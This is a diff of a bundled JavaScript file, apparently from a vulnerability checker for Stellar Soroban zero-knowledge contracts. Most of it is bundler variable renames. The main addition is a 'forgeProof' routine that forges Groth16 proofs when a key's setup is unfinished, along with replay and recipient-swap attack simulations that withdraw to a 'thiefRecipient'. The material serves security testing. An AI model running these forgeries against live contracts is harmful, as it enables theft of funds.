@@ -12,11 +12,11 @@ var __esm = (fn, res, err) => function __init() {
     throw err = [e], e;
   }
 };
-var __commonJS = (cb, mod2) => function __require() {
+var __commonJS = (cb, mod3) => function __require() {
   try {
-    return mod2 || (0, cb[__getOwnPropNames(cb)[0]])((mod2 = { exports: {} }).exports, mod2), mod2.exports;
+    return mod3 || (0, cb[__getOwnPropNames(cb)[0]])((mod3 = { exports: {} }).exports, mod3), mod3.exports;
   } catch (e) {
-    throw mod2 = 0, e;
+    throw mod3 = 0, e;
   }
 };
 var __export = (target, all) => {
@@ -31,13 +31,13 @@ var __copyProps = (to, from, except, desc) => {
   }
   return to;
 };
-var __toESM = (mod2, isNodeMode, target) => (target = mod2 != null ? __create(__getProtoOf(mod2)) : {}, __copyProps(
+var __toESM = (mod3, isNodeMode, target) => (target = mod3 != null ? __create(__getProtoOf(mod3)) : {}, __copyProps(
   // If the importer is in node compatibility mode or this is not an ESM
   // file that has been converted to a CommonJS file using a Babel-
   // compatible transform (i.e. "__esModule" has not been set), then set
   // "default" to the CommonJS "module.exports" for node compatibility.
-  isNodeMode || !mod2 || !mod2.__esModule ? __defProp(target, "default", { value: mod2, enumerable: true }) : target,
-  mod2
+  isNodeMode || !mod3 || !mod3.__esModule ? __defProp(target, "default", { value: mod3, enumerable: true }) : target,
+  mod3
 ));
 
 // node_modules/@stellar/js-xdr/dist/js-xdr.mjs
@@ -39886,7 +39886,7 @@ var init_keypair = __esm({
 
 // node_modules/bignumber.js/dist/bignumber.mjs
 function clone(configObject) {
-  var div, convertBase, basePrefix = /^(-?)0([xbo])(?=[^.])/i, isInfinityOrNaN = /^-?(Infinity|NaN)$/, whitespaceOrPlus = /^\s*\+(?!-)|^\s+|\s+$/g, P2 = BigNumber3.prototype = { constructor: BigNumber3, toString: null, valueOf: null }, ONE2 = new BigNumber3(1), DECIMAL_PLACES = 20, ROUNDING_MODE = 4, TO_EXP_NEG = -7, TO_EXP_POS = 21, MIN_EXP = -1e7, MAX_EXP = 1e7, CRYPTO = false, STRICT = true, MODULO_MODE = 1, POW_PRECISION = 0, FORMAT = {
+  var div, convertBase, basePrefix = /^(-?)0([xbo])(?=[^.])/i, isInfinityOrNaN = /^-?(Infinity|NaN)$/, whitespaceOrPlus = /^\s*\+(?!-)|^\s+|\s+$/g, P3 = BigNumber3.prototype = { constructor: BigNumber3, toString: null, valueOf: null }, ONE2 = new BigNumber3(1), DECIMAL_PLACES = 20, ROUNDING_MODE = 4, TO_EXP_NEG = -7, TO_EXP_POS = 21, MIN_EXP = -1e7, MAX_EXP = 1e7, CRYPTO = false, STRICT = true, MODULO_MODE = 1, POW_PRECISION = 0, FORMAT = {
     prefix: "",
     negativeSign: "-",
     positiveSign: "",
@@ -40705,15 +40705,15 @@ function clone(configObject) {
     str = e <= TO_EXP_NEG || e >= TO_EXP_POS ? toExponential(str, e) : toFixedPoint(str, e, "0");
     return n.s < 0 ? "-" + str : str;
   }
-  P2.absoluteValue = P2.abs = function() {
+  P3.absoluteValue = P3.abs = function() {
     var x = new BigNumber3(this);
     if (x.s < 0) x.s = 1;
     return x;
   };
-  P2.comparedTo = function(y, b) {
+  P3.comparedTo = function(y, b) {
     return compare(this, new BigNumber3(y, b));
   };
-  P2.decimalPlaces = P2.dp = function(dp, rm) {
+  P3.decimalPlaces = P3.dp = function(dp, rm) {
     var c, n, v, x = this;
     if (dp != null) {
       return round(
@@ -40728,13 +40728,13 @@ function clone(configObject) {
     if (n < 0) n = 0;
     return n;
   };
-  P2.dividedBy = P2.div = function(y, b) {
+  P3.dividedBy = P3.div = function(y, b) {
     return div(this, new BigNumber3(y, b), DECIMAL_PLACES, ROUNDING_MODE);
   };
-  P2.dividedToIntegerBy = P2.idiv = function(y, b) {
+  P3.dividedToIntegerBy = P3.idiv = function(y, b) {
     return div(this, new BigNumber3(y, b), 0, 1);
   };
-  P2.exponentiatedBy = P2.pow = function(n, m) {
+  P3.exponentiatedBy = P3.pow = function(n, m) {
     var half, isModExp, i, k, more, nIsBig, nIsNeg, nIsOdd, y, x = this;
     n = new BigNumber3(n);
     if (n.c && !n.isInteger()) {
@@ -40803,44 +40803,44 @@ function clone(configObject) {
     if (nIsNeg) y = ONE2.div(y);
     return m ? y.mod(m) : k ? round(y, POW_PRECISION, ROUNDING_MODE, more) : y;
   };
-  P2.integerValue = function(rm) {
+  P3.integerValue = function(rm) {
     var n = new BigNumber3(this);
     return round(n, n.e + 1, rm == null ? ROUNDING_MODE : intCheck(rm, 0, 8));
   };
-  P2.isEqualTo = P2.eq = function(y, b) {
+  P3.isEqualTo = P3.eq = function(y, b) {
     return compare(this, new BigNumber3(y, b)) === 0;
   };
-  P2.isFinite = function() {
+  P3.isFinite = function() {
     return !!this.c;
   };
-  P2.isGreaterThan = P2.gt = function(y, b) {
+  P3.isGreaterThan = P3.gt = function(y, b) {
     return compare(this, new BigNumber3(y, b)) > 0;
   };
-  P2.isGreaterThanOrEqualTo = P2.gte = function(y, b) {
+  P3.isGreaterThanOrEqualTo = P3.gte = function(y, b) {
     return (b = compare(this, new BigNumber3(y, b))) === 1 || b === 0;
   };
-  P2.isInteger = function() {
+  P3.isInteger = function() {
     return !!this.c && bitFloor(this.e / LOG_BASE) > this.c.length - 2;
   };
-  P2.isLessThan = P2.lt = function(y, b) {
+  P3.isLessThan = P3.lt = function(y, b) {
     return compare(this, new BigNumber3(y, b)) < 0;
   };
-  P2.isLessThanOrEqualTo = P2.lte = function(y, b) {
+  P3.isLessThanOrEqualTo = P3.lte = function(y, b) {
     return (b = compare(this, new BigNumber3(y, b))) === -1 || b === 0;
   };
-  P2.isNaN = function() {
+  P3.isNaN = function() {
     return !this.s;
   };
-  P2.isNegative = function() {
+  P3.isNegative = function() {
     return this.s < 0;
   };
-  P2.isPositive = function() {
+  P3.isPositive = function() {
     return this.s > 0;
   };
-  P2.isZero = function() {
+  P3.isZero = function() {
     return !!this.c && this.c[0] == 0;
   };
-  P2.minus = function(y, b) {
+  P3.minus = function(y, b) {
     var i, j, t, xLTy, x = this, a = x.s;
     y = new BigNumber3(y, b);
     b = y.s;
@@ -40907,7 +40907,7 @@ function clone(configObject) {
     }
     return normalise(y, xc, ye);
   };
-  P2.modulo = P2.mod = function(y, b) {
+  P3.modulo = P3.mod = function(y, b) {
     var q, s, x = this;
     y = new BigNumber3(y, b);
     if (!x.c || !y.s || y.c && !y.c[0]) {
@@ -40928,7 +40928,7 @@ function clone(configObject) {
     if (!y.c[0] && MODULO_MODE == 1) y.s = x.s;
     return y;
   };
-  P2.multipliedBy = P2.times = function(y, b) {
+  P3.multipliedBy = P3.times = function(y, b) {
     var c, e, i, j, k, m, xcL, xlo, xhi, ycL, ylo, yhi, zc, base, sqrtBase, x = this, xc = x.c, yc = (y = new BigNumber3(y, b)).c;
     if (!xc || !yc || !xc[0] || !yc[0]) {
       if (!x.s || !y.s || xc && !xc[0] && !yc || yc && !yc[0] && !xc) {
@@ -40980,12 +40980,12 @@ function clone(configObject) {
     }
     return normalise(y, zc, e);
   };
-  P2.negated = function() {
+  P3.negated = function() {
     var x = new BigNumber3(this);
     x.s = -x.s || null;
     return x;
   };
-  P2.plus = function(y, b) {
+  P3.plus = function(y, b) {
     var t, x = this, a = x.s;
     y = new BigNumber3(y, b);
     b = y.s;
@@ -41032,7 +41032,7 @@ function clone(configObject) {
     }
     return normalise(y, xc, ye);
   };
-  P2.precision = P2.sd = function(sd, rm) {
+  P3.precision = P3.sd = function(sd, rm) {
     var c, n, v, x = this;
     if (sd != null && sd !== !!sd) {
       return round(
@@ -41051,10 +41051,10 @@ function clone(configObject) {
     if (sd && x.e + 1 > n) n = x.e + 1;
     return n;
   };
-  P2.shiftedBy = function(k) {
+  P3.shiftedBy = function(k) {
     return this.times("1e" + intCheck(k, -MAX_SAFE_INTEGER, MAX_SAFE_INTEGER));
   };
-  P2.squareRoot = P2.sqrt = function() {
+  P3.squareRoot = P3.sqrt = function() {
     var m, n, r, rep, t, x = this, c = x.c, s = x.s, e = x.e, dp = DECIMAL_PLACES + 4, half = new BigNumber3("0.5");
     if (s !== 1 || !c || !c[0]) {
       return new BigNumber3(!s || s < 0 && (!c || c[0]) ? NaN : c ? x : 1 / 0);
@@ -41109,19 +41109,19 @@ function clone(configObject) {
     return round(r, r.e + DECIMAL_PLACES + 1, ROUNDING_MODE, m);
   };
   if (typeof BigInt == "function") {
-    P2.toBigInt = function(rm) {
+    P3.toBigInt = function(rm) {
       var x = this;
       if (!x.c) return null;
       return BigInt(format(x, x.e + 1, rm));
     };
   }
-  P2.toExponential = function(dp, rm) {
+  P3.toExponential = function(dp, rm) {
     return format(this, dp == null ? dp : intCheck(dp, 0, MAX5) + 1, rm, 1);
   };
-  P2.toFixed = function(dp, rm) {
+  P3.toFixed = function(dp, rm) {
     return format(this, dp == null ? dp : intCheck(dp, -MAX5, MAX5) + this.e + 1, rm);
   };
-  P2.toFormat = function(dp, rm, options) {
+  P3.toFormat = function(dp, rm, options) {
     var isNeg, min, max, str, x = this;
     if (options == null) {
       options = FORMAT;
@@ -41191,7 +41191,7 @@ function clone(configObject) {
     }
     return (options.prefix || "") + (isNeg ? options.negativeSign || "" : x.s > 0 ? options.positiveSign || "" : "") + str + (options.suffix || "");
   };
-  P2.toFraction = function(md) {
+  P3.toFraction = function(md) {
     var d, d0, d1, d2, e, exp, n, n0, n1, q, r, s, xd, xn, x = this, xc = x.c;
     if (md != null) {
       n = new BigNumber3(md);
@@ -41236,10 +41236,10 @@ function clone(configObject) {
     MAX_EXP = exp;
     return r;
   };
-  P2.toNumber = function() {
+  P3.toNumber = function() {
     return +valueOf(this);
   };
-  P2.toObject = function() {
+  P3.toObject = function() {
     var x = this;
     return {
       c: x.c ? x.c.slice() : null,
@@ -41247,10 +41247,10 @@ function clone(configObject) {
       s: x.s
     };
   };
-  P2.toPrecision = function(sd, rm) {
+  P3.toPrecision = function(sd, rm) {
     return format(this, sd == null ? sd : intCheck(sd, 1, MAX5), rm, 2);
   };
-  P2.toString = function(b) {
+  P3.toString = function(b) {
     var str, n = this, s = n.s, e = n.e;
     if (e === null) {
       if (s) {
@@ -41270,10 +41270,10 @@ function clone(configObject) {
     }
     return str;
   };
-  P2.valueOf = P2.toJSON = function() {
+  P3.valueOf = P3.toJSON = function() {
     return valueOf(this);
   };
-  P2._isBigNumber = true;
+  P3._isBigNumber = true;
   if (configObject != null) BigNumber3.set(configObject);
   return BigNumber3;
 }
@@ -55184,10 +55184,10 @@ var require_buffer = __commonJS({
       byteLength2 = byteLength2 >>> 0;
       if (!noAssert) checkOffset(offset, byteLength2, this.length);
       let val = this[offset];
-      let mul = 1;
+      let mul2 = 1;
       let i = 0;
-      while (++i < byteLength2 && (mul *= 256)) {
-        val += this[offset + i] * mul;
+      while (++i < byteLength2 && (mul2 *= 256)) {
+        val += this[offset + i] * mul2;
       }
       return val;
     };
@@ -55198,9 +55198,9 @@ var require_buffer = __commonJS({
         checkOffset(offset, byteLength2, this.length);
       }
       let val = this[offset + --byteLength2];
-      let mul = 1;
-      while (byteLength2 > 0 && (mul *= 256)) {
-        val += this[offset + --byteLength2] * mul;
+      let mul2 = 1;
+      while (byteLength2 > 0 && (mul2 *= 256)) {
+        val += this[offset + --byteLength2] * mul2;
       }
       return val;
     };
@@ -55258,13 +55258,13 @@ var require_buffer = __commonJS({
       byteLength2 = byteLength2 >>> 0;
       if (!noAssert) checkOffset(offset, byteLength2, this.length);
       let val = this[offset];
-      let mul = 1;
+      let mul2 = 1;
       let i = 0;
-      while (++i < byteLength2 && (mul *= 256)) {
-        val += this[offset + i] * mul;
+      while (++i < byteLength2 && (mul2 *= 256)) {
+        val += this[offset + i] * mul2;
       }
-      mul *= 128;
-      if (val >= mul) val -= Math.pow(2, 8 * byteLength2);
+      mul2 *= 128;
+      if (val >= mul2) val -= Math.pow(2, 8 * byteLength2);
       return val;
     };
     Buffer4.prototype.readIntBE = function readIntBE(offset, byteLength2, noAssert) {
@@ -55272,13 +55272,13 @@ var require_buffer = __commonJS({
       byteLength2 = byteLength2 >>> 0;
       if (!noAssert) checkOffset(offset, byteLength2, this.length);
       let i = byteLength2;
-      let mul = 1;
+      let mul2 = 1;
       let val = this[offset + --i];
-      while (i > 0 && (mul *= 256)) {
-        val += this[offset + --i] * mul;
+      while (i > 0 && (mul2 *= 256)) {
+        val += this[offset + --i] * mul2;
       }
-      mul *= 128;
-      if (val >= mul) val -= Math.pow(2, 8 * byteLength2);
+      mul2 *= 128;
+      if (val >= mul2) val -= Math.pow(2, 8 * byteLength2);
       return val;
     };
     Buffer4.prototype.readInt8 = function readInt8(offset, noAssert) {
@@ -55365,11 +55365,11 @@ var require_buffer = __commonJS({
         const maxBytes = Math.pow(2, 8 * byteLength2) - 1;
         checkInt(this, value, offset, byteLength2, maxBytes, 0);
       }
-      let mul = 1;
+      let mul2 = 1;
       let i = 0;
       this[offset] = value & 255;
-      while (++i < byteLength2 && (mul *= 256)) {
-        this[offset + i] = value / mul & 255;
+      while (++i < byteLength2 && (mul2 *= 256)) {
+        this[offset + i] = value / mul2 & 255;
       }
       return offset + byteLength2;
     };
@@ -55382,10 +55382,10 @@ var require_buffer = __commonJS({
         checkInt(this, value, offset, byteLength2, maxBytes, 0);
       }
       let i = byteLength2 - 1;
-      let mul = 1;
+      let mul2 = 1;
       this[offset + i] = value & 255;
-      while (--i >= 0 && (mul *= 256)) {
-        this[offset + i] = value / mul & 255;
+      while (--i >= 0 && (mul2 *= 256)) {
+        this[offset + i] = value / mul2 & 255;
       }
       return offset + byteLength2;
     };
@@ -55486,14 +55486,14 @@ var require_buffer = __commonJS({
         checkInt(this, value, offset, byteLength2, limit - 1, -limit);
       }
       let i = 0;
-      let mul = 1;
+      let mul2 = 1;
       let sub = 0;
       this[offset] = value & 255;
-      while (++i < byteLength2 && (mul *= 256)) {
+      while (++i < byteLength2 && (mul2 *= 256)) {
         if (value < 0 && sub === 0 && this[offset + i - 1] !== 0) {
           sub = 1;
         }
-        this[offset + i] = (value / mul >> 0) - sub & 255;
+        this[offset + i] = (value / mul2 >> 0) - sub & 255;
       }
       return offset + byteLength2;
     };
@@ -55505,14 +55505,14 @@ var require_buffer = __commonJS({
         checkInt(this, value, offset, byteLength2, limit - 1, -limit);
       }
       let i = byteLength2 - 1;
-      let mul = 1;
+      let mul2 = 1;
       let sub = 0;
       this[offset + i] = value & 255;
-      while (--i >= 0 && (mul *= 256)) {
+      while (--i >= 0 && (mul2 *= 256)) {
         if (value < 0 && sub === 0 && this[offset + i + 1] !== 0) {
           sub = 1;
         }
-        this[offset + i] = (value / mul >> 0) - sub & 255;
+        this[offset + i] = (value / mul2 >> 0) - sub & 255;
       }
       return offset + byteLength2;
     };
@@ -56135,10 +56135,18 @@ init_scval();
 var RPC_URL = "https://soroban-testnet.stellar.org";
 var NETWORK = Networks.TESTNET;
 var server = new rpc_exports.Server(RPC_URL);
-async function simulate(sourceG, contractId, func, scvalArgs) {
-  const acct = await server.getAccount(sourceG);
-  const tx = new TransactionBuilder(acct, { fee: "10000000", networkPassphrase: NETWORK }).addOperation(new Contract(contractId).call(func, ...scvalArgs)).setTimeout(60).build();
-  const sim = await server.simulateTransaction(tx);
+var servers = /* @__PURE__ */ new Map([[RPC_URL, server]]);
+var serverFor = (url) => {
+  if (!url || url === RPC_URL) return server;
+  if (!servers.has(url)) servers.set(url, new rpc_exports.Server(url));
+  return servers.get(url);
+};
+async function simulate(sourceG, contractId, func, scvalArgs, net = {}) {
+  const srv = serverFor(net.rpcUrl);
+  const passphrase = net.networkPassphrase || NETWORK;
+  const acct = await srv.getAccount(sourceG);
+  const tx = new TransactionBuilder(acct, { fee: "10000000", networkPassphrase: passphrase }).addOperation(new Contract(contractId).call(func, ...scvalArgs)).setTimeout(60).build();
+  const sim = await srv.simulateTransaction(tx);
   if (rpc_exports.Api.isSimulationError(sim)) {
     const m = sim.error.match(/Error\(Contract, #(\d+)\)/);
     return { ok: false, errorCode: m ? Number(m[1]) : null, errorRaw: sim.error.split("\n")[0] };
@@ -56154,12 +56162,57 @@ async function simulate(sourceG, contractId, func, scvalArgs) {
 // engine/src/encoding.mjs
 var import_buffer = __toESM(require_buffer(), 1);
 var be32 = (d) => import_buffer.Buffer.from(BigInt(d).toString(16).padStart(64, "0"), "hex");
+var g1Hex = (p) => import_buffer.Buffer.concat([be32(p[0]), be32(p[1])]).toString("hex");
 var g2Hex = (p) => import_buffer.Buffer.concat([be32(p[0][1]), be32(p[0][0]), be32(p[1][1]), be32(p[1][0])]).toString("hex");
 var bytesVal = (h) => xdr_exports.ScVal.scvBytes(import_buffer.Buffer.from(h, "hex"));
 var proofScVal = (p) => xdr_exports.ScVal.scvMap(["a", "b", "c"].map((k) => new xdr_exports.ScMapEntry({ key: xdr_exports.ScVal.scvSymbol(k), val: bytesVal(p[k]) })));
 var u256 = (dec) => nativeToScVal(BigInt(dec), { type: "u256" });
 var addr = (g) => new Address(g).toScVal();
 var setupUnfinished = (vk) => g2Hex(vk.vk_gamma_2) === g2Hex(vk.vk_delta_2);
+
+// engine/src/forge.mjs
+var P2 = 21888242871839275222246405745257275088696311157297823662689037894645226208583n;
+var mod2 = (a) => (a % P2 + P2) % P2;
+var inv = (a) => {
+  let base = mod2(a), e = P2 - 2n, r = 1n;
+  while (e > 0n) {
+    if (e & 1n) r = r * base % P2;
+    base = base * base % P2;
+    e >>= 1n;
+  }
+  return r;
+};
+var toPt = (c) => [mod2(BigInt(c[0])), mod2(BigInt(c[1]))];
+var add = (Pt, Q) => {
+  if (!Pt) return Q;
+  if (!Q) return Pt;
+  const [x1, y1] = Pt, [x2, y2] = Q;
+  if (x1 === x2 && mod2(y1 + y2) === 0n) return null;
+  const m = x1 === x2 && y1 === y2 ? mod2(mod2(3n * x1 * x1) * inv(mod2(2n * y1))) : mod2(mod2(y2 - y1) * inv(mod2(x2 - x1)));
+  const x3 = mod2(m * m - x1 - x2);
+  return [x3, mod2(m * (x1 - x3) - y1)];
+};
+var mul = (k, Pt) => {
+  let r = null, base = Pt, e = mod2(k);
+  while (e > 0n) {
+    if (e & 1n) r = add(r, base);
+    base = add(base, base);
+    e >>= 1n;
+  }
+  return r;
+};
+var neg = (Pt) => Pt && [Pt[0], mod2(-Pt[1])];
+function forgeProof(vk, publicSignals) {
+  if (!Array.isArray(vk.IC) || vk.IC.length < 2)
+    throw new Error("verification key has no usable IC array");
+  const n = vk.IC.length - 1;
+  if (!Array.isArray(publicSignals) || publicSignals.length !== n)
+    throw new Error(`this key expects ${n} public inputs, got ${publicSignals?.length}`);
+  let vkx = toPt(vk.IC[0]);
+  for (let i = 0; i < n; i++) vkx = add(vkx, mul(BigInt(publicSignals[i]), toPt(vk.IC[i + 1])));
+  const c = neg(vkx);
+  return { a: g1Hex(vk.vk_alpha_1), b: g2Hex(vk.vk_beta_2), c: g1Hex([c[0].toString(), c[1].toString()]) };
+}
 
 // engine/src/engine.mjs
 var VERDICT = { GOT_THROUGH: "Got through", BLOCKED: "Blocked", COULDNT_TELL: "Couldn't tell" };
@@ -56172,7 +56225,8 @@ async function replay(ctx) {
     ctx.attacker,
     ctx.target,
     "withdraw",
-    [proofScVal(p.sor), u256(p.public[1]), u256(p.public[2]), addr(ctx.honestRecipient)]
+    [proofScVal(p.sor), u256(p.public[1]), u256(p.public[2]), addr(ctx.honestRecipient)],
+    ctx.net
   );
   if (r.ok) return mk(
     1,
@@ -56203,7 +56257,8 @@ async function recipientSwap(ctx) {
     ctx.attacker,
     ctx.target,
     "withdraw",
-    [proofScVal(p.sor), u256(p.public[1]), u256(p.public[2]), addr(ctx.thiefRecipient)]
+    [proofScVal(p.sor), u256(p.public[1]), u256(p.public[2]), addr(ctx.thiefRecipient)],
+    ctx.net
   );
   if (r.ok) return mk(
     2,
@@ -56245,12 +56300,32 @@ async function forgedProof(ctx) {
       fix
     );
   }
-  const p = ctx.forgedProof;
+  let p = ctx.forgedProof;
+  if (!p) {
+    try {
+      const sample = ctx.replayProof || ctx.swapProof;
+      const root = sample?.public?.[0];
+      if (root === void 0)
+        throw new Error("need a sample proof (replayProof/swapProof) to read the app's root");
+      const recipientField = ctx.swapProof?.public?.[2] ?? "0";
+      const pub = [String(root), "999888777", String(recipientField)];
+      p = { sor: forgeProof(ctx.vk, pub), public: pub };
+    } catch (e) {
+      return mk(
+        3,
+        "Fake proof against unfinished setup",
+        VERDICT.COULDNT_TELL,
+        `The key's setup looks unfinished (gamma == delta), which is the flaw, but a forged proof couldn't be built here: ${e.message}. The browser "test your app" check still flags this from the key alone.`,
+        fix
+      );
+    }
+  }
   const r = await simulate(
     ctx.attacker,
     ctx.target,
     "withdraw",
-    [proofScVal(p.sor), u256(p.public[1]), u256(p.public[2]), addr(ctx.thiefRecipient)]
+    [proofScVal(p.sor), u256(p.public[1]), u256(p.public[2]), addr(ctx.thiefRecipient)],
+    ctx.net
   );
   if (r.ok) return mk(
     3,
